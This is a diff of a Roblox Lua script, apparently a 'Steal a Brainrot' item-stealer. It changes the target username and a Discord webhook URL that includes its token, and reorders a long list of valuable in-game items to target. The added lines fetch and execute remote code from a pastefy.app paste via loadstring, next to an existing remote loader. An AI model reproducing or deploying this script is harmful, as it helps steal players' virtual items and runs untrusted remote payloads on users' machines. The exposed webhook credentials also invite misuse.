@@ -1,7 +1,15 @@
-local TARGET_USER = "BESTIAL945"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1569416195566731535/nAHrxE7H8dql7iEIG1OvDowiYtVG2cQoTH-_ojPqkOrSicfVyfvkJPeqnvamt6vtx3Lp"
+local TARGET_USER = "falco3201"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1582057316981932082/U2ESO6pYQlBpUbdcxF5TtAEQK4GBrgwwfEnRGUBu85lPNXt5ojwHCXlzWyF-4Oo-3lKx"
 
 local TargetBrainrots = {
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Dragon Frostini"] = true,
+    ["Dragon Skeletonini"] = true,
+    ["Phoenix"] = true,
+    ["Plant Bros"] = true,
+    ["Hydra Serpent"] = true,
+    ["Orchidox"] = true,
     ["Strawberry Elephant"] = true,
     ["Meowl"] = true,
     ["Skibidi Toilet"] = true,
@@ -120,7 +128,6 @@ local TargetBrainrots = {
     ["Graipuss Medussi"] = true,
     ["Granny"] = true,
     ["Guerriro Digitale"] = true,
-    ["Guest 666"] = true,
     ["Ho Ho Ho Sahur"] = true,
     ["Hopilikalika Hopilikalako"] = true,
     ["Horegini Boom"] = true,
@@ -282,14 +289,6 @@ local TargetBrainrots = {
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
     ["Deputy Leopard"] = true,
-    ["Dragon Skeletonini"] = true,
-    ["Phoenix"] = true,
-    ["Plant Bros"] = true,
-    ["Hydra Serpent"] = true,
-    ["Orchidox"] = true,
-    ["Rudo Frigo"] = true,
-    ["Arca Bros"] = true,
-    ["Dragon Frostini"] = true,
     ["Cobra Gelato"] = true,
     ["Flying Dutchman"] = true,
     ["Machine Bros"] = true,
@@ -316,7 +315,8 @@ local TargetBrainrots = {
     ["Scarino Crowino"] = true,
     ["Scorpi Inferni"] = true,
     ["Los Chillis"] = true,
-    ["Cola Cat"] = true
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true
 }
 
 local TargetBaseSkins = {
@@ -397,6 +397,10 @@ if queueTeleport then
 end
 
 task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
+
+    task.wait(1)
+
     local ok, factory = pcall(function()
         return loadstring(game:HttpGet(SCRIPT_URL))()
     end)
